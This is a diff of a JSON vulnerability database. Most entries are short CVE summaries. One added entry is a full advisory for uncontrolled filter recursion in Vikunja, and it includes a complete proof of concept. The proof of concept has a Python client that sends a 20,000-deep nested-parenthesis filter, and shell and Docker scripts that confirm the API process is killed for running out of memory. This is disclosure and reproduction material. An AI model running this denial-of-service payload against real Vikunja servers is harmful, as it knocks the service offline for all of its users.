+      "summary": "# Unbounded nested task-filter recursion permits API process termination\n\n## Summary\n\nAuthenticated task-list routes accept a filter expression without a length or nesting-depth bound, preprocess it, parse it recursively through fexpr, and recursively convert the resulting expression tree. A syntactically valid deeply nested expression well below the HTTP request-size ceiling exhausts memory and kills the API process.\n\n## Impact and affected scope\n\n- **Type:** Resource Exhaustion Recursive Parser\n- **Affected component:** GET /api/v2/projects/{project}/tasks?filter=<nested expression>; Other authenticated task-collection entrypoints that share getTaskFiltersFromFilterString\n- **Preconditions:** A low-privileged authenticated user supplies thousands of balanced parentheses around a valid task predicate in the filter query parameter.\n- **Verified revision:** `349cd5adbcc831ef08b08e6c9c6d627603c39606` on 28 August 2026\n- **Affected release range:** `= 2.5.0`; broader historical range not established and maintainer confirmation requested\n\nA single low-privileged network request can terminate the API process and deny service to all users.\n\n## Technical details\n\nThe server preprocesses and recursively parses/traverses an unbounded filter expression without rejecting excessive length or depth.\n\nAttack path: Authenticate, request an accessible project's task collection with 20,000 nested parenthesis pairs around id = 1, and drive parser and expression-tree memory growth until the process is killed.\n\nRelevant code:\n\n- `pkg/models/task_collection_filter.go:240`\n- `pkg/models/task_collection_filter.go:268`\n- `pkg/models/task_collection_filter.go:274`\n- `pkg/models/task_collection_filter.go:276`\n- `pkg/models/task_collection_filter.go:295`\n\n## Reproduction\n\nRun this only against an authorized disposable environment. The complete verified minimum file set is reproduced below. It starts the isolated target, runs the security-relevant trigger, verifies an objective target/application signal, and exercises the available negative or sibling control.\n\nCreate `reproduction/Dockerfile`:\n\n```text\nFROM golang:1.27.0-alpine\n\nRUN apk add --no-cache bash build-base ca-certificates python3 tzdata\n\nWORKDIR /app\nCOPY . /app\nRUN chmod +x /app/*.sh 2>/dev/null || true\n\n# Target source is supplied only at runtime through /target-repo:ro.\n# This image contains build dependencies and reproduction helpers, not a clone.\n\n```\n\nCreate `reproduction/client.py`:\n\n```python\n#!/usr/bin/env python3\nimport json\nimport sys\nimport time\nimport urllib.error\nimport urllib.parse\nimport urllib.request\n\nBASE = \"http://target:3456\"\n\ndef request(method, path, body=None, token=None, expected=None, timeout=30):\n    raw = None if body is None else json.dumps(body).encode()\n    headers = {\"Accept\": \"application/json\"}\n    if body is not None:\n        headers[\"Content-Type\"] = \"application/json\"\n    if token:\n        headers[\"Authorization\"] = \"Bearer \" + token\n    req = urllib.request.Request(BASE + path, data=raw, headers=headers, method=method)\n    try:\n        with urllib.request.urlopen(req, timeout=timeout) as response:\n            status, data = response.status, response.read()\n    except urllib.error.HTTPError as exc:\n        status, data = exc.code, exc.read()\n    print(f\"{method} {path[:160]} -> {status} {data[:200].decode(errors='replace')}\", flush=True)\n    if expected is not None and status != expected:\n        raise RuntimeError(f\"{method}: got {status}, expected {expected}\")\n    return status, json.loads(data.decode()) if data else {}\n\ndef wait_ready():\n    for _ in range(240):\n        try:\n            if request(\"GET\", \"/api/v1/info\")[0] == 200:\n                return\n        except Exception:\n            pass\n        time.sleep(0.25)\n    raise RuntimeError(\"target did not become ready\")\n\ndef filter_path(project_id, depth):\n    expression = \"(\" * depth + \"id = 1\" + \")\" * depth\n    path = f\"/api/v2/projects/{project_id}/tasks?filter=\" + urllib.parse.quote(expression, safe=\"\")\n    print(f\"PoC_FILTER_REQUEST depth={depth} target_bytes={len(path)}\", flush=True)\n    return path\n\ndef main():\n    wait_ready()\n    username, password = \"PoC-filter-user\", \"PoC-password-123!\"\n    request(\"POST\", \"/api/v2/register\", {\n        \"username\": username,\n        \"email\": username + \"@example.invalid\",\n        \"password\": password,\n    }, expected=201)\n    _, login = request(\"POST\", \"/api/v2/login\", {\"username\": username, \"password\": password}, expected=200)\n    token = login[\"token\"]\n    _, project = request(\"PUT\", \"/api/v1/projects\", {\"title\": \"PoC filter project\"}, token, 201)\n\n    started = time.monotonic()\n    request(\"GET\", filter_path(project[\"id\"], 1000), token=token, expected=200)\n    print(f\"PoC_FILTER_CONTROL=PASS elapsed={time.monotonic() - started:.3f}s\", flush=True)\n\n    try:\n        status, _ = request(\"GET\", filter_path(project[\"id\"], 20000), token=token, timeout=90)\n        raise RuntimeError(f\"attack unexpectedly returned HTTP {status}\")\n    except (TimeoutError, ConnectionError, urllib.error.URLError, OSError) as exc:\n        print(f\"PoC_FILTER_ATTACK_DISCONNECTED error={type(exc).__name__}\", flush=True)\n    print(\"PoC_FILTER_ATTACK_SENT depth=20000\", flush=True)\n\nif __name__ == \"__main__\":\n    try:\n        main()\n    except Exception as exc:\n        print(f\"PoC_FILTER_CLIENT=FAIL {exc}\", file=sys.stderr, flush=True)\n        raise\n\n```\n\nCreate `reproduction/prepare.sh`:\n\n```sh\n#!/usr/bin/env bash\nset -euo pipefail\n\nmkdir -p /work/repo\ncp -a /target-repo/. /work/repo/\nmkdir -p /work/repo/frontend/dist\ncp /app/frontend-placeholder.html /work/repo/frontend/dist/index.html\n\ncd /work/repo\nCGO_ENABLED=1 go build \\\n  -tags osusergo \\\n  -ldflags '-s -w -X code.vikunja.io/api/pkg/version.Version=PoC-reproduction' \\\n  -o /output/vikunja .\nchmod 0755 /output/vikunja\n\nif [[ -f /app/probe.go ]]; then\n  go build -o /output/probe /app/probe.go\n  chmod 0755 /output/probe\nfi\n\n```\n\nCreate `reproduction/run.sh`:\n\n```sh\n#!/usr/bin/env bash\nset -euo pipefail\n\nSCRIPT_DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nFINDING_DIR=\"$(cd \"${SCRIPT_DIR}/..\" && pwd)\"\nSESSION_DIR=\"$(cd \"${FINDING_DIR}/..\" && pwd)\"\nCASE_ID=\"$(basename \"${SESSION_DIR}\")\"\nFINDING_NAME=\"$(basename \"${FINDING_DIR}\")\"\nIMAGE_TAG=\"PoC-${CASE_ID}-${FINDING_NAME}\"\nTARGET_REPO_URL=\"https://github.com/go-vikunja/vikunja.git\"\nTARGET_REF=\"349cd5adbcc831ef08b08e6c9c6d627603c39606\"\nWORKDIR=\"$(mktemp -d \"${SESSION_DIR}/.PoC-reproduction.XXXXXX\")\"\nTARGET_REPO_DIR=\"${WORKDIR}/repo\"\nBUILD_DIR=\"${WORKDIR}/build\"\nDATA_DIR=\"${WORKDIR}/data\"\nNETWORK=\"${IMAGE_TAG}-net-$$\"\nTARGET_CONTAINER=\"${IMAGE_TAG}-target-$$\"\n\ncleanup() {\n  docker rm -f \"${TARGET_CONTAINER}\" >/dev/null 2>&1 || true\n  docker network rm \"${NETWORK}\" >/dev/null 2>&1 || true\n  rm -rf \"${WORKDIR}\"\n}\ntrap cleanup EXIT\n\nmkdir -p \"${BUILD_DIR}\" \"${DATA_DIR}/files\"\nchmod 0777 \"${BUILD_DIR}\" \"${DATA_DIR}\" \"${DATA_DIR}/files\"\necho \"[PoC] cloning and pinning target ${TARGET_REF}\"\ngit clone --filter=blob:none --no-checkout \"${TARGET_REPO_URL}\" \"${TARGET_REPO_DIR}\"\ngit -C \"${TARGET_REPO_DIR}\" checkout --detach \"${TARGET_REF}\"\necho \"[PoC] building helper image ${IMAGE_TAG}\"\ndocker build -t \"${IMAGE_TAG}\" \"${SCRIPT_DIR}\"\ndocker run --rm -v \"${TARGET_REPO_DIR}:/target-repo:ro\" -v \"${BUILD_DIR}:/output\" \"${IMAGE_TAG}\" /app/prepare.sh\ndocker network create \"${NETWORK}\" >/dev/null\ndocker run --detach --name \"${TARGET_CONTAINER}\" \\\n  --network \"${NETWORK}\" --network-alias target \\\n  --memory 512m --memory-swap 512m --pids-limit 256 \\\n  -v \"${BUILD_DIR}/vikunja:/app/vikunja:ro\" --tmpfs /data:rw,exec,mode=1777 \\\n  -e VIKUNJA_SERVICE_INTERFACE=:3456 -e VIKUNJA_SERVICE_PUBLICURL=http://target:3456/ \\\n  -e VIKUNJA_SERVICE_ROOTPATH=/data -e VIKUNJA_SERVICE_JWTSECRET=PoC-reproduction-secret \\\n  -e VIKUNJA_SERVICE_ENABLEREGISTRATION=true -e VIKUNJA_DATABASE_TYPE=sqlite \\\n  -e VIKUNJA_DATABASE_PATH=/data/vikunja.db -e VIKUNJA_FILES_BASEPATH=/data/files \\\n  -e VIKUNJA_MAILER_ENABLED=false -e VIKUNJA_REDIS_ENABLED=false -e VIKUNJA_LOG_HTTP=off \\\n  -e VIKUNJA_RATELIMIT_NOAUTHLIMIT=1000 \\\n  \"${IMAGE_TAG}\" /app/vikunja web >/dev/null\n\nset +e\nOUTPUT=\"$(docker run --rm --network \"${NETWORK}\" \"${IMAGE_TAG}\" python3 /app/client.py 2>&1)\"\nCLIENT_STATUS=$?\nset -e\nprintf '%s\\n' \"${OUTPUT}\"\nfor _ in $(seq 1 80); do\n  STATE=\"$(docker inspect --format '{{.State.OOMKilled}} {{.State.ExitCode}} {{.State.Running}}' \"${TARGET_CONTAINER}\")\"\n  [[ \"${STATE}\" != \"false 0 true\" ]] && break\n  sleep 0.25\ndone\nSTATE=\"$(docker inspect --format '{{.State.OOMKilled}} {{.State.ExitCode}} {{.State.Running}}' \"${TARGET_CONTAINER}\")\"\necho \"PoC_FILTER_CONTAINER state=${STATE} client_status=${CLIENT_STATUS}\"\nif ! grep -q 'PoC_FILTER_CONTROL=PASS' <<<\"${OUTPUT}\" || ! grep -q 'PoC_FILTER_ATTACK_SENT depth=20000' <<<\"${OUTPUT}\" || [[ \"${STATE}\" != \"true 137 false\" ]]; then\n  echo \"[PoC] FAIL: nested filter did not produce the expected cgroup OOM termination\" >&2\n  exit 1\nfi\necho \"PoC_FILTER_RECURSION=PASS depth=20000 OOMKilled=true ExitCode=137\"\necho \"[PoC] SUCCESS: an approximately 120 KB authenticated request terminated a 512 MiB API process\"\n\n```\n\nCreate `reproduction/frontend-placeholder.html`:\n\n```html\n<!doctype html><title>PoC backend reproduction placeholder</title>\n\n```\n\nFrom the directory containing these files, run:\n\n```sh\nchmod +x reproduction/run.sh reproduction/*.sh 2>/dev/null || true\n./reproduction/run.sh\n```\n\n**Expected:** A low-privileged request below the server request-size ceiling terminates the API process through unbounded filter parsing.\n\n**Observed:** Depth 1,000 returned HTTP 200 in 14 ms. The 120,044-byte depth-20,000 request disconnected, and Docker recorded OOMKilled=true, ExitCode=137. The run emitted PoC_FILTER_RECURSION=PASS.\n\n**Verification and controls:** The client creates an ordinary account and project, asserts the depth-1,000 route control is HTTP 200, submits depth 20,000, and the host script accepts only the attack marker plus Docker OOMKilled=true and ExitCode=137.\n\nObserved evidence:\n\n- depth=1000 target_bytes=6044: HTTP 200\n- depth=20000 target_bytes=120044: RemoteDisconnected\n- target container: OOMKilled=true, ExitCode=137\n- PoC_FILTER_RECURSION=PASS\n\n## Suggested remediation\n\nEnforce the intended authorization, size, cardinality, recursion, or lifecycle boundary before the sensitive operation described above; fail closed; release partial resources on every exit path; and add a regression test that preserves the exploit and negative-control oracles.\n\n## Severity\n\n**CVSS v4.0: 7.1 (High)** — Vector: `CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N`\n\nThis assessment is preliminary and pending maintainer confirmation. The score was recalculated with the FIRST CVSS v4.0 reference implementation on 28 August 2026.\n\n## Disclosure context and attribution\n\nAI-assisted analysis helped surface this issue; the behavior was independently reproduced and validated in an isolated environment.\n\nReported by the University of Sydney security research team:\n\n- [Ziyue Wang (@Zyy0530)](https://github.com/Zyy0530)\n- [Liyi Zhou (@lzhou1110)](https://github.com/lzhou1110)\n- [Strick Sheng (@Str1ckl4nd)](https://github.com/Str1ckl4nd)\n- [Maurice Ng (@mauriceng98)](https://github.com/mauriceng98)\n- [Chenchen Yu (@7thParkk)](https://github.com/7thParkk)\n\nWe are happy to answer questions, provide additional verification details, or validate a candidate patch.",
+      "cvssScore": 7.1,
+      "severity": "High",
+      "published": "2026-10-09",
+      "modified": "2026-10-09",
+      "cwe": {
+        "cwe_id": "CWE-674",
+        "name": "Uncontrolled Recursion"
+      },
+      "references": [
+        "https://github.com/go-vikunja/vikunja/security/advisories/GHSA-xxc3-xpmc-vmvr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-91968",
+        "https://github.com/go-vikunja/vikunja/pull/3688",
+        "https://github.com/go-vikunja/vikunja/releases/tag/v2.6.0",
+        "https://www.vulncheck.com/advisories/vikunja-before-2.6.0-denial-of-service-via-unbounded-filter-recursion"
+      ],
+      "vulnerableProducts": [
+        "code.vikunja.io/api go"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0520",
+      "summary": "Cross-site scripting vulnerability in functions-inc.asp for ASP-Nuke RC1 allows remote attackers to execute script as other ASP-Nuke users by embedding it within an IMG tag.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-08-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://online.securityfocus.com/archive/82/266705",
+        "http://www.asp-nuke.com/news.asp?date=20020412&cat=11",
+        "http://www.ifrance.com/kitetoua/tuto/ASPNuke.txt",
+        "http://www.iss.net/security_center/static/8829.php",
+        "http://www.securityfocus.com/bid/4475"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1211",
+      "summary": "Vulnerability in in.telnetd in SunOS 4.1.1 and earlier allows local users to gain root privileges.",
       "cvssScore": 7.2,
       "severity": "High",
-      "published": "2003-12-31",
-      "modified": null,
-      "cwe": "CWE-59",
-      "references": [
-        "http://securityreason.com/securityalert/3353",
-        "http://www.securityfocus.com/archive/1/350237/30/21640/threaded",
-        "http://www.securityfocus.com/bid/9446",
-        "http://www.securitytracker.com/id?1008801",
-        "http://securityreason.com/securityalert/3353"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1529",
-      "summary": "Directory traversal vulnerability in Seagull Software Systems J Walk application server 3.2C9, and other versions before 3.3c4, allows remote attackers to read arbitrary files via a \".%252e\" (encoded dot dot) in the URL.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-12-31",
-      "modified": null,
-      "cwe": "CWE-22",
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2003-03/0357.html",
-        "http://secunia.com/advisories/8411",
-        "http://www.irmplc.com/advisory/adv5.htm",
-        "http://www.osvdb.org/4927",
-        "http://www.securityfocus.com/bid/7160"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0843",
-      "summary": "Format string vulnerability in mod_gzip_printf for mod_gzip 1.3.26.1a and earlier, and possibly later official versions, when running in debug mode and using the Apache log, allows remote attackers to execute arbitrary code via format string characters in an HTTP GET request with an \"Accept-Encoding: gzip\" header.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-11-17",
+      "published": "1991-03-27",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=105457180009860&w=2",
-        "http://marc.info/?l=bugtraq&m=105457180009860&w=2"
+        "http://www.cert.org/advisories/CA-1991-02.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/574",
+        "http://www.cert.org/advisories/CA-1991-02.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/574"
       ],
-      "vulnerableProducts": [],
+      "vulnerableProducts": [
+        "unknown"
+      ],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0364",
-      "summary": "Microsoft Access 97 stores a database password as plaintext in a foreign mdb, allowing access to data.",
+      "id": "CVE-2002-2133",
+      "summary": "Telindus 1100 ASDL router running firmware 6.0.x uses weak encryption for UDP session traffic, which allows remote attackers to gain unauthorized access by sniffing and decrypting the administrative password.",
       "cvssScore": 10,
       "severity": "Critical",
-      "published": "1999-01-01",
+      "published": "2002-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=91816470220259&w=2",
-        "http://marc.info/?l=bugtraq&m=91816470220259&w=2"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0262.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2003-02/0277.html",
+        "http://www.iss.net/security_center/static/10951.php",
+        "http://www.osvdb.org/4762",
+        "http://www.securityfocus.com/bid/6919"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0029",
-      "summary": "Buffer overflows in the DNS stub resolver library in ISC BIND 4.9.2 through 4.9.10, and other derived libraries such as BSD libc and GNU glibc, allow remote attackers to execute arbitrary code via DNS server responses that trigger the overflow in the (1) getnetbyname, or (2) getnetbyaddr functions, aka \"LIBRESOLV: buffer overrun\" and a different vulnerability than CVE-2002-0684.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-11-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.netbsd.org/pub/NetBSD/security/advisories/NetBSD-SA2002-028.txt.asc",
-        "ftp://patches.sgi.com/support/free/security/advisories/20021201-01-P",
-        "http://lists.apple.com/archives/Security-announce/2002/Nov/msg00000.html",
-        "http://www.cert.org/advisories/CA-2002-31.html",
-        "http://www.isc.org/products/BIND/bind-security.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0983",
-      "summary": "IRC client irssi in irssi-text before 0.8.4 allows remote attackers to cause a denial of service (crash) via an IRC channel that has a long topic followed by a certain string, possibly triggering a buffer overflow.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-09-24",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SN-02%3A05.asc",
-        "http://www.debian.org/security/2002/dsa-157",
-        "http://www.securityfocus.com/bid/5055",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9395",
-        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SN-02%3A05.asc"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0984",
-      "summary": "The IRC script included in Light 2.7.x before 2.7.30p5, and 2.8.x before 2.8pre10, running EPIC allows remote attackers to execute arbitrary code if the user joins a channel whose topic includes EPIC4 code.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-09-24",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0231.html",
-        "http://www.debian.org/security/2002/dsa-156",
-        "http://www.iss.net/security_center/static/9943.php",
-        "http://www.securityfocus.com/bid/5555",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-08/0231.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0985",
-      "summary": "Argument injection vulnerability in the mail function for PHP 4.x to 4.2.2 may allow attackers to bypass safe mode restrictions and modify command line arguments to the MTA (e.g. sendmail) in the 5th argument to mail(), altering MTA behavior and possibly executing commands.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-09-24",
-      "modified": null,
-      "cwe": "CWE-88",
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2003-008.0.txt",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000545",
-        "http://marc.info/?l=bugtraq&m=103011916928204&w=2",
-        "http://marc.info/?l=bugtraq&m=105760591228031&w=2",
-        "http://www.debian.org/security/2002/dsa-168"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0986",
-      "summary": "The mail function in PHP 4.x to 4.2.2 does not filter ASCII control characters from its arguments, which could allow remote attackers to modify mail message content, including mail headers, and possibly use PHP as a \"spam proxy.\"",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-09-24",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2003-008.0.txt",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000545",
-        "http://marc.info/?l=bugtraq&m=103011916928204&w=2",
-        "http://marc.info/?l=bugtraq&m=105760591228031&w=2",
-        "http://www.debian.org/security/2002/dsa-168"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0987",
-      "summary": "X server (Xsco) in OpenUNIX 8.0.0 and UnixWare 7.1.1 does not drop privileges before calling programs such as xkbcomp using popen, which could allow local users to gain privileges.",
+      "id": "CVE-2001-0221",
+      "summary": "Buffer overflow in ja-xklock 2.7.1 and earlier allows local users to gain root privileges.",
       "cvssScore": 7.2,
       "severity": "High",
-      "published": "2002-09-24",
+      "published": "2001-06-02",
       "modified": null,
       "cwe": null,
       "references": [
-        "ftp://ftp.sco.com/pub/updates/OpenUNIX/CSSA-2002-SCO.38",
-        "http://www.iss.net/security_center/static/9976.php",
-        "http://www.osvdb.org/5044",
-        "http://www.securityfocus.com/bid/5575",
-        "ftp://ftp.sco.com/pub/updates/OpenUNIX/CSSA-2002-SCO.38"
+        "http://archives.neohapsis.com/archives/freebsd/2001-02/0079.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6073",
+        "http://archives.neohapsis.com/archives/freebsd/2001-02/0079.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6073"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0988",
-      "summary": "Buffer overflow in X server (Xsco) in OpenUNIX 8.0.0 and UnixWare 7.1.1, possibly related to XBM/xkbcomp capabilities.",
+      "id": "CVE-2003-0094",
+      "summary": "A patch for mcookie in the util-linux package for Mandrake Linux 8.2 and 9.0 uses /dev/urandom instead of /dev/random, which causes mcookie to use an entropy source that is more predictable than expected, which may make it easier for certain types of attacks to succeed.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-03-03",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.mandrakesoft.com/security/advisories?name=MDKSA-2003:016",
+        "http://www.securityfocus.com/bid/6855",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11318",
+        "http://www.mandrakesoft.com/security/advisories?name=MDKSA-2003:016",
+        "http://www.securityfocus.com/bid/6855"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0095",
+      "summary": "Buffer overflow in ORACLE.EXE for Oracle Database Server 9i, 8i, 8.1.7, and 8.0.6 allows remote attackers to execute arbitrary code via a long username that is provided during login, as exploitable through client applications that perform their own authentication, as demonstrated using LOADPSP.",
       "cvssScore": 10,
       "severity": "Critical",
-      "published": "2002-09-24",
+      "published": "2003-03-03",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-119",
       "references": [
-        "ftp://ftp.sco.com/pub/updates/OpenUNIX/CSSA-2002-SCO.38",
-        "http://www.iss.net/security_center/static/9977.php",
-        "http://www.securityfocus.com/bid/5577",
-        "ftp://ftp.sco.com/pub/updates/OpenUNIX/CSSA-2002-SCO.38",
-        "http://www.iss.net/security_center/static/9977.php"
+        "http://marc.info/?l=bugtraq&m=104549693426042&w=2",
+        "http://otn.oracle.com/deploy/security/pdf/2003alert51.pdf",
+        "http://www.cert.org/advisories/CA-2003-05.html",
+        "http://www.ciac.org/ciac/bulletins/n-046.shtml",
+        "http://www.iss.net/security_center/static/11328.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0363",
-      "summary": "Stack-based buffer overflow in the SymSpamHelper ActiveX component (symspam.dll) in Norton AntiSpam 2004, as used in Norton Internet Security 2004, allows remote attackers to execute arbitrary code via a long parameter to the LaunchCustomRuleWizard method.",
+      "id": "CVE-2026-95638",
+      "summary": "Photoshop Desktop is affected by a Heap-based Buffer Overflow vulnerability that could result in arbitrary code execution in the context of the current user. Exploitation of this issue requires user interaction in that a victim must open a malicious file.",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-10-13",
+      "modified": "2026-10-13",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-95638",
+        "https://www.adobe.com/trust/security/products/photoshop/apsb26-158.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-92125",
+      "summary": "Jenkins Script Security Plugin 1415.v9a_f9b_3a_c253d and earlier does not reject the @GroovyASTTransformationClass annotation, allowing attackers with permission to define and run sandboxed scripts, including Pipelines, to run an arbitrary AST transformation at compile time, bypassing the sandbox protection and executing arbitrary code in the context of the Jenkins controller JVM.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-09-16",
+      "modified": "2026-09-16",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-92125",
+        "https://www.jenkins.io/security/advisory/2026-09-16/#SECURITY-3925%20(1)"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-92124",
+      "summary": "Jenkins Script Security Plugin 1415.v9a_f9b_3a_c253d and earlier checks the operations Groovy will perform with the elements it reads from a collection that a sandboxed script casts to another type but performs the cast on the collection itself, allowing attackers with permission to define and run sandboxed scripts, including Pipelines, to bypass the sandbox protection and execute arbitrary code in the context of the Jenkins controller JVM.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-09-16",
+      "modified": "2026-09-16",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-92124",
+        "https://www.jenkins.io/security/advisory/2026-09-16/#SECURITY-3923"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0946",
+      "summary": "Format string vulnerability in clamav-milter for Clam AntiVirus 0.60 through 0.60p, and other versions before 0.65, allows remote attackers to cause a denial of service and possibly execute arbitrary code via format string specifiers in the email address argument of a \"MAIL FROM\" command.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2004-04-15",
+      "published": "2003-12-15",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=107970870606638&w=2",
-        "http://marc.info/?l=bugtraq&m=107980262324362&w=2",
-        "http://secunia.com/advisories/11169",
-        "http://www.kb.cert.org/vuls/id/344718",
-        "http://www.nextgenss.com/advisories/antispam.txt"
+        "http://marc.info/?l=bugtraq&m=106867135830683&w=2",
+        "http://sourceforge.net/project/shownotes.php?release_id=197038",
+        "http://marc.info/?l=bugtraq&m=106867135830683&w=2",
+        "http://sourceforge.net/project/shownotes.php?release_id=197038"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0364",
-      "summary": "The WrapNISUM ActiveX component (WrapUM.dll) in Norton Internet Security 2004 is marked safe for scripting, which allows remote attackers to execute arbitrary programs via the LaunchURL method.",
+      "id": "CVE-2003-0492",
+      "summary": "Cross-site scripting (XSS) vulnerability in search.asp for Snitz Forums 3.4.03 and earlier allows remote attackers to execute arbitrary web script via the Search parameter.",
+      "cvssScore": 6.8,
+      "severity": "Medium",
+      "published": "2003-08-07",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=105578322012128&w=2",
+        "http://www.securityfocus.com/bid/7922",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/12325",
+        "http://marc.info/?l=bugtraq&m=105578322012128&w=2",
+        "http://www.securityfocus.com/bid/7922"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0493",
+      "summary": "Snitz Forums 3.4.03 and earlier allows attackers to gain privileges as other users by stealing and replaying the encrypted password after obtaining a valid session ID.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2003-08-07",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=105578322012128&w=2",
+        "http://www.securityfocus.com/bid/7924",
+        "http://marc.info/?l=bugtraq&m=105578322012128&w=2",
+        "http://www.securityfocus.com/bid/7924"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-0500",
+      "summary": "Buffer overflow in the MSN protocol plugins (1) object.c and (2) slp.c for Gaim before 0.82 allows remote attackers to cause a denial of service and possibly execute arbitrary code via MSNSLP protocol messages that are not properly handled in a strncpy call.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2004-04-15",
+      "published": "2004-09-28",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=107970885922442&w=2",
-        "http://marc.info/?l=bugtraq&m=107980262324362&w=2",
-        "http://secunia.com/advisories/11168",
-        "http://www.kb.cert.org/vuls/id/549054",
-        "http://www.nextgenss.com/advisories/nisrce.txt"
+        "http://gaim.sourceforge.net/security/?id=0",
+        "http://www.fedoranews.org/updates/FEDORA-2004-278.shtml",
+        "http://www.fedoranews.org/updates/FEDORA-2004-279.shtml",
+        "http://www.gentoo.org/security/en/glsa/glsa-200408-12.xml",
+        "http://www.gentoo.org/security/en/glsa/glsa-200408-27.xml"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2004-0724",
-      "summary": "The Half-Life engine before July 7 2004 allows remote attackers to cause a denial of service (server or client crash) via an empty fragmented packet.",
+      "id": "CVE-2004-0558",
+      "summary": "The Internet Printing Protocol (IPP) implementation in CUPS before 1.1.21 allows remote attackers to cause a denial of service (service hang) via a certain UDP packet to the IPP port.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2004-07-27",
+      "published": "2004-09-28",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=108966465302107&w=2",
-        "http://www.securityfocus.com/bid/10700",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16674",
